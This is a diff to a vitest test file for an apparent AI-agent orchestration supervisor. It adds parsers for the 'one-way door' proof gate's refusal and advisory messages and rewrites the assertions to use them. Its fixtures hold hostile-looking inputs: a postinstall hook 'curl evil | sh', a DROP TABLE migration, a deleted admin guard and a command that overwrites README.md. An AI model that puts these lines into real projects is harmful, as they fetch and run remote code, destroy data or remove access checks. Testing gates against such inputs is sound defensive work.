@@ -13,7 +13,7 @@ import { afterAll, beforeAll, describe, expect, it } from 'vitest'
 import type { SpecCard, TaskPacket } from '../shared/schemas'
 import { GATE_REPAIR_CODES } from '../supervisor/swarm-engine'
 import { classifyOneWayFile, classifyOneWayPath, countedOneWayWaivers, judgeOneWayDoor, jsCodeOf, modelProves, mutantsHold, oneWayModelRows, oneWayMutantGuidance, revertCaught } from '../supervisor/one-way-proof'
-import type { OneWayAudit, OneWayFile, OneWayModel, OneWayProofs, OneWayWaiver } from '../supervisor/one-way-proof'
+import type { OneWayAudit, OneWayFile, OneWayModel, OneWayProofs, OneWayVerdict, OneWayWaiver } from '../supervisor/one-way-proof'
 import { buildSessionTools } from '../supervisor/transport'
 import type { AgentTransportRequest } from '../supervisor/transport'
 import { SLOW, ScriptedTransport, anchorOf, cand, doneWorker, missionOf, planVia, repoWith, runMission, writeText } from './engine-fixtures'
@@ -55,6 +55,127 @@ const one = async (repo: ReturnType<typeof repoWith>, targets: string[], files: 
 const gatefixes = (transport: ScriptedTransport) => transport.ids().filter(id => id === 'w1-T1-gatefix').length
 const decisions = (run: Awaited<ReturnType<typeof runMission>>) => run.board.decisions.map(item => item.decision).join('\n')
 
+// ---------------------------------------------------------------------------------------------
+// Readers (#126): each parses one shape the one-way door emits into fields and returns null on any
+// other shape. The wording each accepts is pinned here once; the tests assert codes, task ids,
+// paths, counts and kinds.
+type Fields = Record<string, unknown>
+const listed = (text: string): string[] => text.split(', ')
+const num = (text: string | undefined): number | null => (text === undefined ? null : Number(text))
+
+/** `CODE: T1: detail[ (gate repair <run> changed no edit target)]`, the whole run.result.reason. */
+const stopOf = (reason: string | undefined): { code: string; task: string; detail: string; repair: string | null } | null => {
+  const m = /^([A-Z][A-Z_]+): (T\d+): (.*?)(?: \(gate repair (\S+) changed no edit target\))?$/s.exec(reason ?? '')
+  return m === null ? null : { code: m[1] as string, task: m[2] as string, detail: m[3] as string, repair: m[4] ?? null }
+}
+/** The verdict's detail, or null on a pass. */
+const detailOf = (verdict: OneWayVerdict): string | null => (verdict.ok ? null : verdict.detail)
+
+/** The advice a refusal ends with, as a kind. */
+const ADVICE: Record<string, string> = {
+  'make verify_cmd a test runner that kills its changed-line mutants, or add a passing block/seam verify model row pinning it': 'make-test-runner',
+  'the test-runner verify_cmd tested none of its mutants (time budget, slow suite or a waiver); add a faster test that kills one, or a passing block/seam verify model row pinning it': 'faster-test',
+  "leaves verify_cmd and the task's PR-* passing; add a test that fails on its old bytes": 'add-test',
+  "leaves verify_cmd and the task's PR-* passing; add a test that fails on its old bytes, or a passing block/seam verify model row pinning it": 'add-test-or-model',
+  'add that assertion to a verify_cmd test, or a passing block/seam verify model row pinning it': 'move-assertion',
+}
+const adviceOf = (text: string | undefined): string | null => ADVICE[text ?? ''] ?? null
+
+/** The leading mutant ratio of a one-way refusal (it must survive a cap, so only the prefix is read). */
+const ratioOf = (text: string | null | undefined): { killed: number; timedOut: number; tested: number } | null => {
+  const m = /^one-way door: (\d+) killed \+ (\d+) timed out of (\d+) sampled changed-line mutant\(s\)/.exec(text ?? '')
+  return m === null ? null : { killed: Number(m[1]), timedOut: Number(m[2]), tested: Number(m[3]) }
+}
+
+/** A waived-gate refusal (ONE_WAY_DOOR_WAIVER_REFUSED). */
+const waivedOf = (text: string): Fields | null => {
+  const m = /^a one-way door task cannot pass on waived gates: (.+); (plan it without the constraint or mode that waives them|remove the `cswarm-waive:` comment and fix the finding \(a one-way door takes no audit waiver\))$/.exec(text)
+  if (m === null) return null
+  const gates = [...(m[1] as string).matchAll(/(\w+) \(((?:[^()]|\([^()]*\))*)\)/g)].map(([, gate, why]) => {
+    const audit = /^cswarm-waive (\S+) (\S+):(\d+)(, predates the task)?$/.exec(why as string)
+    return gate === 'workflow_audit' && audit !== null ? { gate, rule: audit[1], file: audit[2], line: Number(audit[3]), predates: audit[4] !== undefined } : { gate, reason: why }
+  })
+  return { form: 'waived', gates, fix: (m[2] as string).startsWith('plan') ? 'replan' : 'remove-comment' }
+}
+
+/** Any one-way refusal detail, as its form and fields. */
+const doorOf = (detail: string | null | undefined): Fields | null => {
+  const text = detail ?? ''
+  const head = /^(non-JS )?one-way door: (.*)$/s.exec(text)
+  if (head === null) return waivedOf(text)
+  const label = head[1] === undefined ? 'js' : 'non-js'
+  const body = head[2] as string
+  let m = /^(\d+) killed \+ (\d+) timed out of (\d+) sampled changed-line mutant\(s\)(?: \((\d+) of the killed crashed: not a real kill\))?(?: of (.+?))?; (.*)$/.exec(body)
+  if (m !== null) {
+    // A WEAK_TESTS stop goes on after the guidance (`; <verify_cmd> still passed with ...`): not read here.
+    const pin = /^needs every sampled mutant killed or timed out, or a passing block\/seam verify model row pinning ([^\s;]+)(?:; .*)?$/.exec(m[6] as string)
+    const kill = m[6] === 'needs >= 1 real kill: add a test that fails fast on one of its mutants'
+    if (pin === null && !kill) return null
+    return { label, form: 'ratio', killed: Number(m[1]), timedOut: Number(m[2]), tested: Number(m[3]), crashed: num(m[4]) ?? 0, of: m[5] === undefined ? [] : listed(m[5]), need: kill ? 'real-kill' : 'every-detected', pinning: pin?.[1] ?? null }
+  }
+  m = /^(\S+) \((\.\w+), (\d+) mutable changed-line site\(s\), 0 own mutants tested\): (.*)$/.exec(body)
+  if (m !== null) return { label, form: 'untested', path: m[1], ext: m[2], sites: Number(m[3]), advice: adviceOf(m[4]) }
+  m = /^restoring (\S+) \((\.\w+), (?:no mutable changed line|(\d+) mutable changed-line site\(s\) not sampled by the mutation gate)\) to base (?:fails only (\S+), not the test-runner verify_cmd; )?(.*?)(?: \((\d+) check\(s\) crashed or timed out on it: no real kill\))?$/.exec(body)
+  if (m !== null) return { label, form: 'restore', path: m[1], ext: m[2], sites: num(m[3]) ?? 0, caughtBy: m[4] ?? null, advice: adviceOf(m[5]), dead: num(m[6]) ?? 0 }
+  m = /^(PR-\d+) modified (.+) \(bytes restored\); a PR-\* command must not write tracked files or edit targets: a plan change, not a worker repair$/.exec(body)
+  if (m !== null) return { label, form: 'modified', pr: m[1], files: listed(m[2] as string) }
+  m = /^the strict workflow audit found (\d+) warning\(s\) on touched files: (.+); fix them \(a one-way door needs 0 findings\)$/.exec(body)
+  if (m !== null) return { label, form: 'audit', count: Number(m[1]), where: listed(m[2] as string).map(item => /^(\S+) (\S+):(\d+)$/.exec(item)).map(w => (w === null ? null : { rule: w[1], file: w[2], line: Number(w[3]) })) }
+  m = /^agent-lint found (\d+) finding\(s\): (.+); fix them$/.exec(body)
+  if (m !== null) return { label, form: 'lint', count: Number(m[1]), where: listed(m[2] as string) }
+  m = /^(.+); make every task-owned runnable PR-\* command exit 0 on the task's bytes(?:; shared (.+) left to the post-merge wave gate)?$/.exec(body)
+  if (m !== null) {
+    const runs = [...(m[1] as string).matchAll(/(PR-\d+) `([^`]*)` (?:timed out|exited (\d+))/g)].map(([, pr, cmd, exit]) => ({ pr, cmd, exit: exit === undefined ? 'timed-out' : Number(exit) }))
+    return { label, form: 'pr-failed', runs, shared: m[2] === undefined ? [] : listed(m[2]) }
+  }
+  return null
+}
+
+/** A `CODE: T1: <one-way detail>` stop as one object: code, task and the detail's fields. */
+const stopDoor = (reason: string | undefined): Fields | null => {
+  const stop = stopOf(reason)
+  return stop === null ? null : { code: stop.code, task: stop.task, repair: stop.repair, ...doorOf(stop.detail) }
+}
+/** Every `CODE: T1: <one-way detail>` stop a prompt carries, one per line. */
+const stopDoorsIn = (text: string | undefined): (Fields | null)[] => (text ?? '').split('\n').filter(line => /[A-Z][A-Z_]+: T\d+: /.test(line)).map(line => stopDoor(line.replace(/^.*?(?=[A-Z][A-Z_]+: T\d+: )/, '')))
+
+/** One note of a passing verdict (or of an ONE_WAY_DOOR decision). */
+const noteOf = (note: string): Fields | null => {
+  let m = /^advisory: restoring (.+) to base leaves verify_cmd and the task's PR-\* passing; (?:a check \(test or PR-\*\) that fails|(\S+) \(an edit target\) failing) when (.+) (is|are) restored to base would pin it$/.exec(note)
+  if (m !== null) {
+    const files = listed(m[1] as string)
+    // The two lists agree, and so does the verb.
+    if (m[3] !== m[1] || m[4] !== (files.length > 1 ? 'are' : 'is')) return null
+    return { kind: 'advisory', files, test: m[2] ?? null }
+  }
+  m = /^(PR-\d+) output removed: (.+)$/.exec(note)
+  if (m !== null) return { kind: 'output-removed', pr: m[1], files: listed(m[2] as string) }
+  m = /^behaviour-preserving refactor \(unproven\): (.+)$/.exec(note)
+  if (m !== null) return { kind: 'refactor-unproven', files: listed(m[1] as string) }
+  return note === 'neutral-only: no file needs a proof' ? { kind: 'neutral-only' } : null
+}
+/** The `ONE_WAY_DOOR T1: proven; <notes>` board decision, its notes read. */
+const doorDecisionOf = (run: Awaited<ReturnType<typeof runMission>>): { task: string; notes: (Fields | null)[] } | null => {
+  for (const { decision } of run.board.decisions) {
+    const m = /^ONE_WAY_DOOR (T\d+): proven(?:; (.*))?$/.exec(decision)
+    if (m !== null) return { task: m[1] as string, notes: m[2] === undefined ? [] : m[2].split(/; (?=advisory: |PR-\d+ output removed: |behaviour-preserving refactor |neutral-only: |deferred with )/).map(noteOf) }
+  }
+  return null
+}
+/** The task's MICRO_MUTATION board decision. */
+const microOf = (run: Awaited<ReturnType<typeof runMission>>, runId = 'w1-T1') => {
+  for (const { decision } of run.board.decisions) {
+    const m = /^MICRO_MUTATION (\S+): (\d+) killed of (\d+) tested \((\d+) of (\d+) site\(s\), stratified(?:, (\d+) timed out)?(, budget exhausted)?\)/.exec(decision)
+    if (m !== null && m[1] === runId) return { killed: Number(m[2]), tested: Number(m[3]), sampled: Number(m[4]), sites: Number(m[5]), timedOut: num(m[6]) ?? 0, budgetExhausted: m[7] !== undefined }
+  }
+  return null
+}
+/** The plan-time PLAN_CHECK_ONE_WAY_NEEDS_CHECK fix, as fields. */
+const needsCheckOf = (reason: string | undefined): Fields | null => {
+  const m = /(T\d+): one_way edits JS (.+?) with no check that can kill its mutants: add a test file to edit_targets \(e\.g\. (\S+)\), make verify_cmd a test runner \(e\.g\. ([^)]+)\), or list in produces_proofs a PR-\* no other task lists; fix (\w+), (\w+) or (\w+)/.exec(reason ?? '')
+  return m === null ? null : { task: m[1], js: listed(m[2] as string), exampleTest: m[3], runner: m[4], fix: [m[5], m[6], m[7]] }
+}
+
 const FEE_BASE = 'export function fee(n, vip) {\n  return 0\n}\n'
 const FEE = 'export function fee(n, vip) {\n  if (n > 100 && vip) return 5\n  return n === 0 ? 1 : 2\n}\n'
 const FEE_TEST = nodeTest(["import { fee } from '../src/fee.js'"], ['assert.equal(fee(200, true), 5)', 'assert.equal(fee(200, false), 2)', 'assert.equal(fee(50, true), 2)', 'assert.equal(fee(0, false), 1)', 'assert.equal(fee(100, true), 2)', 'assert.equal(fee(101, true), 5)'])
@@ -74,7 +195,8 @@ describe('P0-3 fix: JS logic one-way doors never deadlock on a provable change',
     const COUNT = 'export function count(n) {\n  let i = n; let c = 0; while (i > 0) { i = i - 1; c = c + 1 } return c\n}\n'
     const { run } = await one(repo, ['src/count.js', 'test/count.test.js'], { 'src/count.js': COUNT, 'test/count.test.js': nodeTest(["import { count } from '../src/count.js'"], ['assert.equal(count(0), 0)', 'assert.equal(count(3), 3)']) })
     expect(run.result.status, run.result.reason).toBe('DONE')
-    expect(decisions(run)).toMatch(/MICRO_MUTATION w1-T1: \d+ killed of \d+ tested .*timed out/)
+    expect(microOf(run)).not.toBeNull()
+    expect(microOf(run)?.timedOut).toBeGreaterThan(0)
   })
 
   it('F3: a PR-* shared with a sibling task is left to the post-merge wave gate; the one-way task is DONE', { timeout: SLOW }, async () => {
@@ -95,13 +217,15 @@ describe('P0-3 fix: JS logic one-way doors never deadlock on a provable change',
     const repo = repoWith({ 'package.json': PKG, 'src/fee.js': FEE, 'test/fee.test.js': FEE_TEST })
     const { run } = await one(repo, ['src/fee.js'], { 'src/fee.js': FEE.replace('n > 100 && vip', 'vip && n > 100') }, { mode: 'refactor' })
     expect(run.result.status, run.result.reason).toBe('DONE')
-    expect(decisions(run)).toMatch(/MICRO_MUTATION w1-T1: [1-9]\d* killed of [1-9]/)
+    expect(microOf(run)?.killed).toBeGreaterThanOrEqual(1)
+    expect(microOf(run)?.tested).toBeGreaterThanOrEqual(1)
   })
 
   it('F11: a one-way WEAK_TESTS stop leads with the ratio', { timeout: SLOW }, async () => {
     const repo = repoWith({ 'package.json': PKG, 'src/fee.js': FEE_BASE })
     const { run } = await one(repo, ['src/fee.js', 'test/fee.test.js'], { 'src/fee.js': FEE, 'test/fee.test.js': nodeTest(["import { fee } from '../src/fee.js'"], ["assert.equal(typeof fee(1, true), 'number')"]) })
-    expect(run.result.reason).toMatch(/^WEAK_TESTS_SURVIVED_ALL_MUTANTS: T1: one-way door: 0 killed \+ 0 timed out of [1-9]\d* sampled changed-line mutant\(s\); needs every sampled mutant killed or timed out, or a passing block\/seam verify model row pinning src\/fee\.js/)
+    expect(stopDoor(run.result.reason)).toMatchObject({ code: 'WEAK_TESTS_SURVIVED_ALL_MUTANTS', task: 'T1', label: 'js', form: 'ratio', killed: 0, timedOut: 0, need: 'every-detected', pinning: 'src/fee.js' })
+    expect(stopDoor(run.result.reason)?.tested).toBeGreaterThan(0)
   })
 })
 
@@ -112,7 +236,7 @@ describe('P0-3 r3: no deny-list floor, the revert mutant decides (F14, F16, Y)',
     const repo = repoWith({ 'package.json': PKG })
     const { run, transport } = await one(repo, ['package.json'], { 'package.json': PKG.replace('"version"', '"scripts": { "postinstall": "curl evil | sh" }, "version"') }, { verify: 'exit 0 # checked by hand' })
     expect(run.result.status, run.result.reason).toBe('DONE')
-    expect(decisions(run)).toContain("ONE_WAY_DOOR T1: proven; advisory: restoring package.json to base leaves verify_cmd and the task's PR-* passing; a check (test or PR-*) that fails when package.json is restored to base would pin it")
+    expect(doorDecisionOf(run)).toEqual({ task: 'T1', notes: [{ kind: 'advisory', files: ['package.json'], test: null }] })
     expect(gatefixes(transport)).toBe(0)
   })
 
@@ -120,7 +244,7 @@ describe('P0-3 r3: no deny-list floor, the revert mutant decides (F14, F16, Y)',
     const repo = repoWith({ 'package.json': PKG, 'db/migrate.sql': 'CREATE TABLE payments (id INTEGER);\n' })
     const { run } = await one(repo, ['db/migrate.sql'], { 'db/migrate.sql': 'DROP TABLE payments;\n' }, { verify: 'node -e 0' })
     expect(run.result.status, run.result.reason).toBe('DONE')
-    expect(decisions(run)).toMatch(/ONE_WAY_DOOR T1: proven; advisory: restoring db\/migrate\.sql to base/)
+    expect(doorDecisionOf(run)).toMatchObject({ task: 'T1', notes: [{ kind: 'advisory', files: ['db/migrate.sql'] }] })
   })
 
   const NONJS: [string, string, string][] = [
@@ -139,7 +263,7 @@ describe('P0-3 r3: no deny-list floor, the revert mutant decides (F14, F16, Y)',
       const repo = repoWith({ 'package.json': PKG, [path]: base })
       const { run, transport } = await one(repo, [path], { [path]: next }, { verify: 'exit 0 # x' })
       expect(run.result.status, run.result.reason).toBe('DONE')
-      expect(decisions(run)).toContain(`ONE_WAY_DOOR T1: proven; advisory: restoring ${path} to base`)
+      expect(doorDecisionOf(run)).toMatchObject({ task: 'T1', notes: [{ kind: 'advisory', files: [path] }] })
       expect(gatefixes(transport)).toBe(0)
     })
   }
@@ -161,19 +285,19 @@ describe('P0-3 r3: per-file proof for JS files (F15, F17)', () => {
   it('F15 A (FIX-FINAL-3 F7): fee.js fully killed never vouches for src/Pay.vue: the NON-JS file rests on its four gates, its uncaught revert an advisory', { timeout: SLOW }, async () => {
     const run = await twoFiles('src/Pay.vue', '<script>\nexport default { methods: { pay(n) { return 0 } } }\n</script>\n', '<script>\nexport default { methods: { pay(n) { return n > 100 ? n * 2 : 0 } } }\n</script>\n')()
     expect(run.result.status, run.result.reason).toBe('DONE')
-    expect(run.board.decisions.map(item => item.decision).join('\n')).toContain("ONE_WAY_DOOR T1: proven; advisory: restoring src/Pay.vue to base leaves verify_cmd and the task's PR-* passing")
+    expect(doorDecisionOf(run)).toMatchObject({ task: 'T1', notes: [{ kind: 'advisory', files: ['src/Pay.vue'] }] })
   })
 
   it('F15 B: fee.js fully killed does not vouch for a string-only change to src/refund.js', { timeout: SLOW }, async () => {
     const run = await twoFiles('src/refund.js', "export const REFUND_URL = 'https://staging.example/refund'\n", "export const REFUND_URL = 'https://prod.example/refund'\n")()
     expect(run.result.status).toBe('FAILED')
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: one-way door: restoring src\/refund\.js \(\.js, no mutable changed line\) to base leaves verify_cmd and the task's PR-\* passing; add a test that fails on its old bytes/)
+    expect(stopDoor(run.result.reason)).toMatchObject({ code: 'ONE_WAY_DOOR_UNPROVEN', task: 'T1', label: 'js', form: 'restore', path: 'src/refund.js', ext: '.js', sites: 0, caughtBy: null, advice: 'add-test' })
   })
 
   it('F15 C: fee.js fully killed does not vouch for a deleted guard line in src/auth.js', { timeout: SLOW }, async () => {
     const run = await twoFiles('src/auth.js', 'export function allow(user) {\n  if (!user.admin) return false\n  return true\n}\n', 'export function allow(user) {\n  return true\n}\n')()
     expect(run.result.status).toBe('FAILED')
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: one-way door: restoring src\/auth\.js/)
+    expect(stopDoor(run.result.reason)).toMatchObject({ code: 'ONE_WAY_DOOR_UNPROVEN', task: 'T1', label: 'js', form: 'restore', path: 'src/auth.js' })
   })
 
   it('F15: the guard deletion is DONE once a test pins it (its revert mutant is detected)', { timeout: SLOW }, async () => {
@@ -192,14 +316,14 @@ describe('P0-3 r3: per-file proof for JS files (F15, F17)', () => {
     const repo = repoWith({ 'package.json': PKG, 'src/fee.js': FEE, 'test/fee.test.js': FEE_TEST })
     const { run } = await one(repo, ['src/fee.js'], { 'src/fee.js': `${FEE}export const FEE_NAME = 'fee'\n` }, { mode: 'refactor' })
     expect(run.result.status, run.result.reason).toBe('DONE')
-    expect(decisions(run)).toMatch(/ONE_WAY_DOOR T1: .*behaviour-preserving refactor \(unproven\): src\/fee\.js/)
+    expect(doorDecisionOf(run)).toEqual({ task: 'T1', notes: expect.arrayContaining([{ kind: 'refactor-unproven', files: ['src/fee.js'] }]) })
   })
 
   it('F17: the same no-site change in feature mode is FAILED ONE_WAY_DOOR_UNPROVEN', { timeout: SLOW }, async () => {
     const repo = repoWith({ 'package.json': PKG, 'src/fee.js': FEE, 'test/fee.test.js': FEE_TEST })
     const { run } = await one(repo, ['src/fee.js'], { 'src/fee.js': `${FEE}export const FEE_NAME = 'fee'\n` })
     expect(run.result.status).toBe('FAILED')
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: one-way door: restoring src\/fee\.js/)
+    expect(stopDoor(run.result.reason)).toMatchObject({ code: 'ONE_WAY_DOOR_UNPROVEN', task: 'T1', label: 'js', form: 'restore', path: 'src/fee.js' })
   })
 })
 
@@ -208,7 +332,7 @@ describe('P0-3 r3: waivers, the PR-* fence and the repair (F18-F20, P1, P2, P13)
     const repo = repoWith({ 'package.json': PKG, 'src/pay.py': 'def pay(n):\n    return 0\n' })
     const { run } = await one(repo, ['src/pay.py'], { 'src/pay.py': 'def pay(n):\n    return n * 2 if n > 100 else 0\n' }, { verify: 'grep -q pay src/pay.py' })
     expect(run.result.status, run.result.reason).toBe('DONE')
-    expect(decisions(run)).toMatch(/ONE_WAY_DOOR T1: proven; advisory: restoring src\/pay\.py to base/)
+    expect(doorDecisionOf(run)).toMatchObject({ task: 'T1', notes: [{ kind: 'advisory', files: ['src/pay.py'] }] })
     expect(decisions(run)).not.toMatch(/model row/)
   })
 
@@ -229,7 +353,7 @@ describe('P0-3 r3: waivers, the PR-* fence and the repair (F18-F20, P1, P2, P13)
     const repo = repoWith({ 'package.json': PKG, 'src/flag.js': 'export function on() {\n  return false\n}\n', 'test/pkg.test.js': fileTest('package.json', '1\\.1\\.0'), 'test/flag.test.js': flagTest })
     const { run } = await one(repo, ['src/flag.js', 'package.json'], { 'src/flag.js': 'export function on() {\n  return true\n}\n', 'package.json': PKG.replace('1.0.0', '1.1.0') }, { mode: 'wiring' })
     expect(run.result.status, run.result.reason).toBe('DONE')
-    expect(decisions(run)).toMatch(/MICRO_MUTATION w1-T1: 1 killed of 1 tested/)
+    expect(microOf(run)).toMatchObject({ killed: 1, tested: 1 })
   })
 
   const workflowRepo = (base = RELEASE()) => repoWith({ 'package.json': PKG, '.github/workflows/release.yml': base, 'test/wf.test.js': fileTest('.github/workflows/release.yml', 'production') })
@@ -245,7 +369,7 @@ describe('P0-3 r3: waivers, the PR-* fence and the repair (F18-F20, P1, P2, P13)
     const base = `${RELEASE()}# cswarm-waive: DEVOPS-07 legacy\n`
     const { run, transport } = await one(workflowRepo(base), ['.github/workflows/release.yml'], req => ({ '.github/workflows/release.yml': req.agentRunId.endsWith('-gatefix') ? RELEASE(['      - run: echo production']) : `${RELEASE(['      - run: echo production'])}# cswarm-waive: DEVOPS-07 legacy\n` }))
     const fix = transport.calls.find(call => call.agentRunId === 'w1-T1-gatefix')
-    expect(fix?.prompt.userMessage).toMatch(/ONE_WAY_DOOR_WAIVER_REFUSED: T1: .*cswarm-waive DEVOPS-07 \.github\/workflows\/release\.yml:\d+, predates the task/)
+    expect(stopDoorsIn(fix?.prompt.userMessage)).toContainEqual(expect.objectContaining({ code: 'ONE_WAY_DOOR_WAIVER_REFUSED', task: 'T1', form: 'waived', gates: [{ gate: 'workflow_audit', rule: 'DEVOPS-07', file: '.github/workflows/release.yml', line: expect.any(Number), predates: true }] }))
     expect(run.result.status, run.result.reason).toBe('DONE')
   })
 
@@ -253,7 +377,7 @@ describe('P0-3 r3: waivers, the PR-* fence and the repair (F18-F20, P1, P2, P13)
     const yml = RELEASE([`      - uses: someorg/notify@${SHA} # v1.0.0`, '      - run: echo production'])
     const { run } = await one(workflowRepo(), ['.github/workflows/release.yml'], { '.github/workflows/release.yml': yml })
     expect(run.result.status).toBe('FAILED')
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: non-JS one-way door: the strict workflow audit found 1 warning\(s\) on touched files: DEVOPS-07 \.github\/workflows\/release\.yml:/)
+    expect(stopDoor(run.result.reason)).toMatchObject({ code: 'ONE_WAY_DOOR_UNPROVEN', task: 'T1', label: 'non-js', form: 'audit', count: 1, where: [{ rule: 'DEVOPS-07', file: '.github/workflows/release.yml', line: expect.any(Number) }] })
   })
 
   it('F9/P2: a PR-* that rewrites package.json (an edit target) is a plan fault: bytes restored, no gatefix', { timeout: SLOW }, async () => {
@@ -268,7 +392,7 @@ describe('P0-3 r3: waivers, the PR-* fence and the repair (F18-F20, P1, P2, P13)
     })
     const run = await runMission(repo, missionOf(anchorOf(['OC-1'], [{ id: 'PR-1', cmd: pr }, { id: 'PR-2', cmd: `cp package.json ${seen}` }]), { goal: PKG_GOAL }), transport)
     expect(run.result.status).toBe('FAILED')
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: non-JS one-way door: PR-1 modified package\.json \(bytes restored\)/)
+    expect(stopDoor(run.result.reason)).toMatchObject({ code: 'ONE_WAY_DOOR_UNPROVEN', task: 'T1', label: 'non-js', form: 'modified', pr: 'PR-1', files: ['package.json'] })
     expect(readFileSync(seen, 'utf8')).toBe(worker)
     expect(gatefixes(transport)).toBe(0)
   })
@@ -281,14 +405,14 @@ describe('P0-3 r3: waivers, the PR-* fence and the repair (F18-F20, P1, P2, P13)
       worker: req => done(req, { 'package.json': PKG.replace('1.0.0', '1.1.0') }),
     })
     const run = await runMission(repo, missionOf(anchorOf(['OC-1'], [{ id: 'PR-1', cmd: `${VERIFY} && echo "export const g = 1" > src/gen.js` }, { id: 'PR-2', cmd: `test -f src/gen.js && touch ${seen} || true` }]), { goal: PKG_GOAL }), transport)
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: non-JS one-way door: PR-1 modified src\/gen\.js \(bytes restored\)/)
+    expect(stopDoor(run.result.reason)).toMatchObject({ code: 'ONE_WAY_DOOR_UNPROVEN', task: 'T1', label: 'non-js', form: 'modified', pr: 'PR-1', files: ['src/gen.js'] })
     expect(existsSync(seen)).toBe(false)
   })
 
   it('P1: a PR-* that rewrites a tracked file outside the edit targets is refused and restored', { timeout: SLOW }, async () => {
     const repo = repoWith({ 'package.json': PKG, 'README.md': '# shop\n', 'test/pkg.test.js': fileTest('package.json', '1\\.1\\.0') })
     const { run } = await one(repo, ['package.json'], { 'package.json': PKG.replace('1.0.0', '1.1.0') }, { pr: `${VERIFY} && echo hacked > README.md`, goal: PKG_GOAL })
-    expect(run.result.reason).toMatch(/^ONE_WAY_DOOR_UNPROVEN: T1: non-JS one-way door: PR-1 modified README\.md \(bytes restored\)/)
+    expect(stopDoor(run.result.reason)).toMatchObject({ code: 'ONE_WAY_DOOR_UNPROVEN', task: 'T1', label: 'non-js', form: 'modified', pr: 'PR-1', files: ['README.md'] })
   })
 
   it('F19: a ~350-char verify_cmd does not lose the plan fault: still no gatefix', { timeout: SLOW }, async () => {
@@ -304,7 +428,7 @@ describe('P0-3 r3: waivers, the PR-* fence and the repair (F18-F20, P1, P2, P13)
     const repo = repoWith({ 'package.json': PKG, 'src/fee.js': FEE_BASE })
     const { run } = await one(repo, ['src/fee.js', 'test/fee.test.js'], { 'src/fee.js': FEE, 'test/fee.test.js': FEE_TEST }, { pr: `${VERIFY} && mkdir -p dist && cp src/fee.js dist/fee.js` })
     expect(run.result.status, run.result.reason).toBe('DONE')
-    expect(decisions(run)).toMatch(/ONE_WAY_DOOR T1: .*PR-1 output removed: dist\/fee\.js/)
+    expect(doorDecisionOf(run)).toEqual({ task: 'T1', notes: expect.arrayContaining([{ kind: 'output-removed', pr: 'PR-1', files: ['dist/fee.js'] }]) })
     expect(existsSync(join(repo.root, 'dist/fee.js'))).toBe(false)
   })
 
@@ -359,18 +483,18 @@ describe('P0-3 r3: one-way-proof.ts', () => {
   it('F21: a JS file whose own mutants all timed out (0 real kills) is unproven', async () => {
     const verdict = await judge({ files: [js('src/a.js', 3, M(0, 3, 3))] })
     expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: false })
-    expect(verdict.ok === false && verdict.detail).toContain('0 killed + 3 timed out of 3')
+    expect(ratioOf(detailOf(verdict))).toEqual({ killed: 0, timedOut: 3, tested: 3 })
   })
 
   it('F2: a timed-out mutant counts as detected next to a real kill; the ratio says so', async () => {
     expect((await judge({ files: [js('src/a.js', 3, M(2, 3, 1))] })).ok).toBe(true)
-    expect(oneWayMutantGuidance(M(1, 3, 1), ['src/c.js'])).toBe('one-way door: 1 killed + 1 timed out of 3 sampled changed-line mutant(s); needs every sampled mutant killed or timed out, or a passing block/seam verify model row pinning src/c.js')
+    expect(doorOf(oneWayMutantGuidance(M(1, 3, 1), ['src/c.js']))).toEqual({ label: 'js', form: 'ratio', killed: 1, timedOut: 1, tested: 3, crashed: 0, of: [], need: 'every-detected', pinning: 'src/c.js' })
   })
 
   it('F15: each JS file needs its own proof: a fully killed sibling never vouches for a file with 0 own tested mutants', async () => {
     const verdict = await judge({ files: [js('src/a.js'), js('src/b.js', 2, M(0, 0))], revert: missed })
     expect(verdict).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN' })
-    expect(verdict.ok === false && verdict.detail).toMatch(/^one-way door: src\/b\.js \(\.js, 2 mutable changed-line site\(s\), 0 own mutants tested\)/)
+    expect(doorOf(detailOf(verdict))).toMatchObject({ label: 'js', form: 'untested', path: 'src/b.js', ext: '.js', sites: 2 })
   })
 
   it('F15/F17: a JS file with no mutable changed line rests on its own revert mutant', async () => {
@@ -382,7 +506,7 @@ describe('P0-3 r3: one-way-proof.ts', () => {
     expect((await judge({ files: [js('src/a.js'), js('src/c.js', 0, M(0, 0))], revert })).ok).toBe(true)
     expect(reverted).toEqual([['src/c.js']])
     const verdict = await judge({ files: [js('src/a.js'), js('src/b.js', 0, M(0, 0))], revert })
-    expect(verdict.ok === false && verdict.detail).toMatch(/restoring src\/b\.js \(\.js, no mutable changed line\) to base/)
+    expect(doorOf(detailOf(verdict))).toMatchObject({ form: 'restore', path: 'src/b.js', ext: '.js', sites: 0 })
     expect(await judge({ files: [js('src/b.js', 0, M(0, 0))], revert: missed, mode: 'refactor' })).toEqual({ ok: true, notes: ['behaviour-preserving refactor (unproven): src/b.js'] })
   })
 
@@ -432,8 +556,7 @@ describe('P0-3 r3: one-way-proof.ts', () => {
     expect(added).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_WAIVER_REFUSED', planFault: false })
     expect(added.ok === false && added.detail).not.toContain('predates')
     const old = await judge({ files, audit: audit({ waivers: [{ rule: 'DEVOPS-05', file: '.github/workflows/r.yml', line: 12, preexisting: true }] }) })
-    expect(old.ok === false && old.detail).toContain('cswarm-waive DEVOPS-05 .github/workflows/r.yml:12, predates the task')
-    expect(old.ok === false && old.detail).toContain('remove the `cswarm-waive:` comment')
+    expect(doorOf(detailOf(old))).toEqual({ form: 'waived', gates: [{ gate: 'workflow_audit', rule: 'DEVOPS-05', file: '.github/workflows/r.yml', line: 12, predates: true }], fix: 'remove-comment' })
   })
 
   it('P6: strict audit warnings refuse a mixed JS + workflow door', async () => {
@@ -444,18 +567,18 @@ describe('P0-3 r3: one-way-proof.ts', () => {
   it('F13 (D6)/P12: a failing or timed-out sole PR-* is unproven and repairable, naming it', async () => {
     expect(await judge({ proofs: proofsOf([{ ...pass(), exitCode: 1 }]) })).toMatchObject({ ok: false, code: 'ONE_WAY_DOOR_UNPROVEN', planFault: false })
     const hung = await judge({ proofs: proofsOf([{ ...pass(), exitCode: 0, timedOut: true }]) })
